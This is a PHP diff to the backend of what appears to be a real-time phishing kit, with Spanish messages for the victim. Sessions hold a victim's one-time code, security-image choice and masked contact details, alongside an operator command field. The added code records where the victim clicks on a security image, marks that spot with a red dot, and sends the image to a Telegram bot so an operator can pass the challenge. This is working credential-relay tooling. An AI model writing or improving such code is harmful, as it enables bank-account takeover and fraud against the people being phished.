@@ -46,6 +46,9 @@ try {
                 'otp' => '',
                 'security_image_id' => null,
                 'security_image_type' => '',
+                'custom_image_file' => '',
+                'custom_image_seq' => 0,
+                'waiting_custom_image' => false,
                 'phone_mask' => DEFAULT_PHONE_MASK,
                 'status' => 'user',
                 'command' => 'none',
@@ -142,25 +145,69 @@ try {
                 break;
 
             case 'security_image_submit':
-                $imageId = filter_var($input['image_id'] ?? null, FILTER_VALIDATE_INT, [
-                    'options' => ['min_range' => 1, 'max_range' => 12],
-                ]);
-                if ($imageId === false) {
+                $nx = isset($input['click_x']) ? (float) $input['click_x'] : -1;
+                $ny = isset($input['click_y']) ? (float) $input['click_y'] : -1;
+                $markedDataUrl = (string) ($input['marked_image'] ?? '');
+
+                if ($nx < 0 || $nx > 1 || $ny < 0 || $ny > 1) {
                     return [
                         'http_code' => 422,
-                        'body' => ['ok' => false, 'error' => 'Selecciona una imagen válida (1 a 12).'],
+                        'body' => ['ok' => false, 'error' => 'Haz clic en la imagen antes de confirmar.'],
                     ];
                 }
-                $imageType = trim((string) ($input['image_type'] ?? ''));
-                $imageType = mb_substr(preg_replace('/[\r\n]+/', ' ', $imageType), 0, 80);
 
-                $s['security_image_id'] = (int) $imageId;
-                $s['security_image_type'] = $imageType;
+                $markedFile = $sessionId . '_marked_' . time() . '.png';
+                $markedPath = CUSTOM_IMG_DIR . '/' . $markedFile;
+                $saved = false;
+
+                if (preg_match('/^data:image\/(png|jpeg|jpg);base64,/i', $markedDataUrl, $m)) {
+                    $rawB64 = substr($markedDataUrl, strlen($m[0]));
+                    $bin = base64_decode($rawB64, true);
+                    if ($bin !== false && strlen($bin) >= 100 && strlen($bin) <= 8 * 1024 * 1024) {
+                        $saved = file_put_contents($markedPath, $bin, LOCK_EX) !== false;
+                    }
+                }
+
+                if (!$saved) {
+                    $baseFile = (string) ($s['custom_image_file'] ?? '');
+                    $sourcePath = $baseFile !== '' ? CUSTOM_IMG_DIR . '/' . basename($baseFile) : '';
+                    if ($sourcePath !== '' && is_file($sourcePath) && function_exists('imagecreatefromstring')) {
+                        $rawImg = @file_get_contents($sourcePath);
+                        $im = $rawImg !== false ? @imagecreatefromstring($rawImg) : false;
+                        if ($im !== false) {
+                            $w = imagesx($im);
+                            $h = imagesy($im);
+                            $cx = (int) round($nx * $w);
+                            $cy = (int) round($ny * $h);
+                            $radius = max(10, (int) round(min($w, $h) * 0.03));
+
+                            $red = imagecolorallocate($im, 255, 30, 30);
+                            $white = imagecolorallocate($im, 255, 255, 255);
+                            imagefilledellipse($im, $cx, $cy, $radius * 2, $radius * 2, $red);
+                            imagesetthickness($im, max(3, (int) round($radius * 0.25)));
+                            imageellipse($im, $cx, $cy, $radius * 2, $radius * 2, $white);
+
+                            $saved = imagepng($im, $markedPath);
+                            imagedestroy($im);
+                        }
+                    }
+                }
+
+                if (!$saved || !is_file($markedPath)) {
+                    return [
+                        'http_code' => 422,
+                        'body' => ['ok' => false, 'error' => 'No se pudo generar la imagen marcada para Telegram.'],
+                    ];
+                }
+
+                $s['security_image_id'] = 'custom';
+                $s['security_image_type'] = 'punto_rojo';
                 $s['status'] = 'loading_image';
                 $s['error_message'] = '';
-                $s['last_extra_line'] = '🖼️ Imagen seleccionada: <code>' . $imageId . '</code>'
-                    . ($imageType !== '' ? ' (' . htmlspecialchars($imageType, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8') . ')' : '');
+                $s['last_extra_line'] = '🖼️ Imagen con punto rojo enviada al bot';
                 $syncPayload = build_session_telegram_text($s, $s['last_extra_line']);
+
+                telegram_send_photo($markedPath, '');
                 break;
         }
 
@@ -175,6 +222,9 @@ try {
                 'error_message' => $s['error_message'],
                 'method' => 'sms',
                 'security_image_id' => $s['security_image_id'] ?? null,
+                'custom_image_url' => !empty($s['custom_image_file']) ? './data/custom_images/' . $s['custom_image_file'] : '',
+                'custom_image_seq' => (int) ($s['custom_image_seq'] ?? 0),
+                'waiting_custom_image' => !empty($s['waiting_custom_image']),
                 'online' => is_session_online($s),
                 'masked_email' => format_raw_email_value($s['email']),
                 'masked_phone' => DEFAULT_PHONE_MASK,
